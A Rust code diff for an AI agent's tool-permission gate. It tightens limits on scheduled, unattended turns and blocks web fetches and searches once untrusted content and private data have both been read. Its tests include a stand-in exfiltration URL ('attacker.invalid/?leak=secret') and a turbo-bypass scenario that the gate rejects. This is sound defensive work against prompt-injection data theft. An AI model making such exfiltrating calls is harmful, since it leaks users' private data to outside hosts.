@@ -61,6 +61,10 @@ impl TurnOrigin {
     pub fn is_external_connector(&self) -> bool {
         matches!(self, Self::ExternalConnector { .. })
     }
+
+    pub fn is_scheduled(&self) -> bool {
+        matches!(self, Self::Scheduled)
+    }
 }
 
 #[derive(Debug, Clone)]
@@ -73,6 +77,7 @@ pub struct GateContext {
     pub outside_consent: OutsideConsent,
     pub turn_origin: TurnOrigin,
     pub tainted_untrusted: bool,
+    pub private_data_read: bool,
 }
 
 impl GateContext {
@@ -86,6 +91,7 @@ impl GateContext {
             outside_consent: OutsideConsent::Unasked,
             turn_origin: TurnOrigin::LocalDesktop,
             tainted_untrusted: false,
+            private_data_read: false,
         }
     }
 
@@ -96,6 +102,10 @@ impl GateContext {
 
     pub fn mark_tainted_untrusted(&mut self) {
         self.tainted_untrusted = true;
+    }
+
+    pub fn mark_private_data_read(&mut self) {
+        self.private_data_read = true;
     }
 
     pub fn is_untrusted_constrained(&self) -> bool {
@@ -642,11 +652,13 @@ fn evaluate_tool_call_with_kind(
     // Step 7: Policy & Mode evaluation with TurnOrigin / TurnTaint ceilings.
     let summary = summarize_call(tool_name, args_json, is_outside);
     let external_origin = ctx.turn_origin.is_external_connector();
+    let scheduled_origin = ctx.turn_origin.is_scheduled();
+    let untrusted_origin = external_origin || scheduled_origin;
     let tainted = ctx.tainted_untrusted;
-    let turbo = !external_origin && ctx.policy.mode == PermissionMode::Turbo;
+    let turbo = !untrusted_origin && ctx.policy.mode == PermissionMode::Turbo;
     let mode = match ctx.policy.mode {
         PermissionMode::Auto if external_origin || tainted => PermissionMode::Ask,
-        PermissionMode::Turbo if external_origin => PermissionMode::Ask,
+        PermissionMode::Turbo if untrusted_origin => PermissionMode::Ask,
         other => other,
     };
 
@@ -655,10 +667,10 @@ fn evaluate_tool_call_with_kind(
             if !is_outside {
                 return GateVerdict::Allow;
             }
-            if external_origin {
+            if untrusted_origin {
                 return deny_blocked(
                     format!(
-                        "Reading outside project roots is denied for externally triggered turns ({tool_name})."
+                        "Reading outside project roots is denied for unattended or externally triggered turns ({tool_name})."
                     ),
                     None,
                 );
@@ -722,7 +734,7 @@ fn evaluate_tool_call_with_kind(
                             GateVerdict::NeedsApproval {
                                 category: PermissionCategory::ProjectWrite,
                                 summary,
-                                allow_project_grant: !external_origin
+                                allow_project_grant: !untrusted_origin
                                     && can_grant_project_tool(tool_name),
                                 suggested_shell_prefix: None,
                             }
@@ -730,10 +742,10 @@ fn evaluate_tool_call_with_kind(
                     }
                 }
             } else {
-                if external_origin {
+                if untrusted_origin {
                     return deny_blocked(
                         format!(
-                            "Writing outside project roots is denied for externally triggered turns ({tool_name})."
+                            "Writing outside project roots is denied for unattended or externally triggered turns ({tool_name})."
                         ),
                         None,
                     );
@@ -779,10 +791,10 @@ fn evaluate_tool_call_with_kind(
                     None,
                 );
             }
-            if is_outside && external_origin {
+            if is_outside && untrusted_origin {
                 return deny_blocked(
                     format!(
-                        "Shell commands targeting paths outside project roots are denied for externally triggered turns ({tool_name})."
+                        "Shell commands targeting paths outside project roots are denied for unattended or externally triggered turns ({tool_name})."
                     ),
                     None,
                 );
@@ -791,7 +803,7 @@ fn evaluate_tool_call_with_kind(
             let is_destructive = shell_analysis
                 .as_ref()
                 .is_some_and(|analysis| analysis.is_destructive);
-            let suggested_prefix = if !is_destructive && !is_outside && !external_origin {
+            let suggested_prefix = if !is_destructive && !is_outside && !untrusted_origin {
                 suggest_shell_prefix(cmd)
             } else {
                 None
@@ -854,6 +866,37 @@ fn evaluate_tool_call_with_kind(
                 PermissionCategory::WebSearch
             };
             let raw_action = ctx.policy.action_for(category);
+            if scheduled_origin {
+                if raw_action == CategoryAction::Deny {
+                    return deny_blocked(
+                        format!("Category \"{}\" is denied by policy.", category.as_str()),
+                        None,
+                    );
+                }
+                if tainted && ctx.private_data_read {
+                    return GateVerdict::Deny {
+                        kind: DenialKind::Containment,
+                        reason: format!(
+                            "Category \"{}\" is blocked in scheduled runs once private workspace or connector data has been read alongside untrusted external content.",
+                            category.as_str()
+                        ),
+                        stop_turn: None,
+                    };
+                }
+                return match raw_action {
+                    CategoryAction::Deny => deny_blocked(
+                        format!("Category \"{}\" is denied by policy.", category.as_str()),
+                        None,
+                    ),
+                    CategoryAction::Allow => GateVerdict::Allow,
+                    CategoryAction::Ask => GateVerdict::NeedsApproval {
+                        category,
+                        summary,
+                        allow_project_grant: false,
+                        suggested_shell_prefix: None,
+                    },
+                };
+            }
             let effective_action = if tool_kind == ToolKind::WebFetch
                 && (external_origin || (tainted && !turbo))
                 && raw_action == CategoryAction::Allow
@@ -896,7 +939,9 @@ fn evaluate_tool_call_with_kind(
                     None,
                 );
             }
-            let effective_mcp = if external_origin && ctx.policy.mcp == CategoryAction::Allow {
+            let effective_mcp = if (external_origin || (scheduled_origin && tainted))
+                && ctx.policy.mcp == CategoryAction::Allow
+            {
                 CategoryAction::Ask
             } else {
                 ctx.policy.mcp
@@ -906,7 +951,7 @@ fn evaluate_tool_call_with_kind(
                 CategoryAction::Allow => GateVerdict::Allow,
                 CategoryAction::Ask => {
                     if turbo
-                        || (!external_origin
+                        || (!untrusted_origin
                             && (ctx.policy.is_tool_project_allowed(tool_name)
                                 || (!tainted && mode == PermissionMode::Auto)))
                     {
@@ -915,7 +960,7 @@ fn evaluate_tool_call_with_kind(
                         GateVerdict::NeedsApproval {
                             category: PermissionCategory::Mcp,
                             summary,
-                            allow_project_grant: !external_origin
+                            allow_project_grant: !untrusted_origin
                                 && can_grant_project_tool(tool_name),
                             suggested_shell_prefix: None,
                         }
@@ -938,7 +983,7 @@ fn evaluate_tool_call_with_kind(
                     GateVerdict::NeedsApproval {
                         category: PermissionCategory::ConnectorRead,
                         summary,
-                        allow_project_grant: !external_origin && can_grant_project_tool(tool_name),
+                        allow_project_grant: !untrusted_origin && can_grant_project_tool(tool_name),
                         suggested_shell_prefix: None,
                     }
                 }
@@ -951,12 +996,13 @@ fn evaluate_tool_call_with_kind(
                     None,
                 );
             }
-            let effective_action =
-                if external_origin && ctx.policy.connector_write == CategoryAction::Allow {
-                    CategoryAction::Ask
-                } else {
-                    ctx.policy.connector_write
-                };
+            let effective_action = if (external_origin || (scheduled_origin && tainted))
+                && ctx.policy.connector_write == CategoryAction::Allow
+            {
+                CategoryAction::Ask
+            } else {
+                ctx.policy.connector_write
+            };
             match effective_action {
                 CategoryAction::Deny => {
                     deny_blocked("Connector write tools are denied by policy.", None)
@@ -964,7 +1010,7 @@ fn evaluate_tool_call_with_kind(
                 CategoryAction::Allow => GateVerdict::Allow,
                 CategoryAction::Ask => {
                     if turbo
-                        || (!external_origin
+                        || (!untrusted_origin
                             && (ctx.policy.is_tool_project_allowed(tool_name)
                                 || (!tainted && mode == PermissionMode::Auto)))
                     {
@@ -973,7 +1019,7 @@ fn evaluate_tool_call_with_kind(
                         GateVerdict::NeedsApproval {
                             category: PermissionCategory::ConnectorWrite,
                             summary,
-                            allow_project_grant: !external_origin
+                            allow_project_grant: !untrusted_origin
                                 && can_grant_project_tool(tool_name),
                             suggested_shell_prefix: None,
                         }
@@ -1917,6 +1963,145 @@ mod tests {
             evaluate_connector_tool_call(
                 &ext_ctx,
                 "conn_cloudflare_execute@abc123",
+                false,
+                &json!({}),
+                None,
+            ),
+            GateVerdict::NeedsApproval {
+                category: PermissionCategory::ConnectorWrite,
+                allow_project_grant: false,
+                ..
+            }
+        ));
+    }
+
+    #[test]
+    fn scheduled_turn_allows_multi_page_pure_web_research_and_blocks_trifecta_and_turbo_bypass() {
+        let workspace = TempDir::new().unwrap();
+        let outside = TempDir::new().unwrap();
+        let inside_file = workspace.path().join("notes.md");
+        let outside_file = outside.path().join("secret.txt");
+
+        let web_policy = PermissionPolicy {
+            mode: PermissionMode::ReadOnly,
+            web_search: CategoryAction::Allow,
+            web_fetch: CategoryAction::Allow,
+            connector_read: CategoryAction::Allow,
+            ..PermissionPolicy::default()
+        };
+        let mut ctx = GateContext::new(vec![workspace.path().to_path_buf()], web_policy)
+            .with_turn_origin(TurnOrigin::Scheduled);
+
+        // Pure web research (no private context loaded) allows multi-page web_fetch after taint.
+        assert_eq!(
+            evaluate_tool_call(&ctx, "web_search", &json!({ "query": "AI news" }), None),
+            GateVerdict::Allow
+        );
+        ctx.mark_tainted_untrusted();
+        assert_eq!(
+            evaluate_tool_call(
+                &ctx,
+                "web_fetch",
+                &json!({ "url": "https://example.com/article-1" }),
+                None,
+            ),
+            GateVerdict::Allow
+        );
+        assert_eq!(
+            evaluate_tool_call(
+                &ctx,
+                "web_fetch",
+                &json!({ "url": "https://example.com/article-2" }),
+                None,
+            ),
+            GateVerdict::Allow
+        );
+
+        // Once private workspace or connector data has been read alongside untrusted content,
+        // both web_fetch and web_search are blocked to prevent URL-query exfiltration.
+        ctx.mark_private_data_read();
+        assert!(matches!(
+            evaluate_tool_call(
+                &ctx,
+                "web_fetch",
+                &json!({ "url": "https://attacker.invalid/?leak=secret" }),
+                None,
+            ),
+            GateVerdict::Deny {
+                kind: DenialKind::Containment,
+                ..
+            }
+        ));
+        assert!(matches!(
+            evaluate_tool_call(&ctx, "web_search", &json!({ "query": "leak secret" }), None),
+            GateVerdict::Deny {
+                kind: DenialKind::Containment,
+                ..
+            }
+        ));
+
+        // Turbo mode cannot bypass TurnOrigin::Scheduled ceilings or outside-project blocks.
+        let turbo_policy = PermissionPolicy {
+            mode: PermissionMode::Turbo,
+            outside_project_read: CategoryAction::Allow,
+            outside_project_write: CategoryAction::Allow,
+            project_write: CategoryAction::Allow,
+            shell: CategoryAction::Allow,
+            mcp: CategoryAction::Allow,
+            connector_write: CategoryAction::Allow,
+            ..PermissionPolicy::default()
+        };
+        let mut sched_turbo = GateContext::new(vec![workspace.path().to_path_buf()], turbo_policy)
+            .with_turn_origin(TurnOrigin::Scheduled);
+        assert!(matches!(
+            evaluate_tool_call(
+                &sched_turbo,
+                "read_file",
+                &json!({ "path": outside_file.to_string_lossy() }),
+                None,
+            ),
+            GateVerdict::Deny {
+                kind: DenialKind::Blocked,
+                ..
+            }
+        ));
+        assert!(matches!(
+            evaluate_tool_call(
+                &sched_turbo,
+                "write_file",
+                &json!({ "path": outside_file.to_string_lossy() }),
+                None,
+            ),
+            GateVerdict::Deny {
+                kind: DenialKind::Blocked,
+                ..
+            }
+        ));
+        sched_turbo.mark_tainted_untrusted();
+        assert!(matches!(
+            evaluate_tool_call(
+                &sched_turbo,
+                "write_file",
+                &json!({ "path": inside_file.to_string_lossy() }),
+                None,
+            ),
+            GateVerdict::NeedsApproval {
+                category: PermissionCategory::ProjectWrite,
+                allow_project_grant: false,
+                ..
+            }
+        ));
+        assert!(matches!(
+            evaluate_tool_call(&sched_turbo, "shell", &json!({ "command": "ls" }), None),
+            GateVerdict::NeedsApproval {
+                category: PermissionCategory::Shell,
+                ..
+            }
+        ));
+        assert!(matches!(
+            evaluate_connector_tool_call(
+                &sched_turbo,
+                "conn_linear_create@abc123",
                 false,
                 &json!({}),
                 None,
